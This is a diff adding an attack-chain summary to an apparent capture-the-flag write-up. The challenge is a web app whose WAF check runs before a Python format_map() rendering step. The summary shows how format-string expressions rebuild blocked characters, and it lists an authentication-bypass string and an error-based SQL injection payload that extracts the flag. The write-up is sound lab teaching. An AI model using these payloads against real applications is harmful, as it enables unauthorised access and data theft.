@@ -48,6 +48,25 @@ its operators trust the firewall implicitly. We were given the source, which is 
 this challenge: the "WAF" was never a mystery to reverse, so the real task was to find the logical
 gap between *what is checked* and *what is executed*.
 
+## Attack chain at a glance
+
+```text
+ [1] WAF check_malicious()          rejects ' " \ / * - ; # ( ) , and space — on the RAW field
+      │  confirmed byte by byte from the flash message
+      ▼
+ [2] QueryBuilder re-renders SQL    with str.format_map()  ← runs AFTER the check
+      │  a "{name}" left in the username is evaluated at render time, unchecked
+      ▼
+ [3] Bytes synthesised from objects {zzz.get_value.__name__!r:.1} → "'"
+      │  {zzz!s:>1} → " "   ·   {zzz.get_value.__globals__[DirtyString].WAF[9..12]} → ( ) ,
+      ▼
+ [4] Auth bypass                    admin'or'a  →  WHERE username='admin'or'a' AND password='…'
+      ▼
+ [5] Error-based extraction         extractvalue(1,concat(0x7e,SUBSTR((SELECT flag…),N)))
+      └─▶ FLAG{S4n1t1z3_4ll_But_50uRc3_H45_W4y_In}
+          (verify with a 0x… literal — the flag's own { } are eaten by format_map)
+```
+
 ## Reconnaissance
 
 1. Fingerprint the stack.
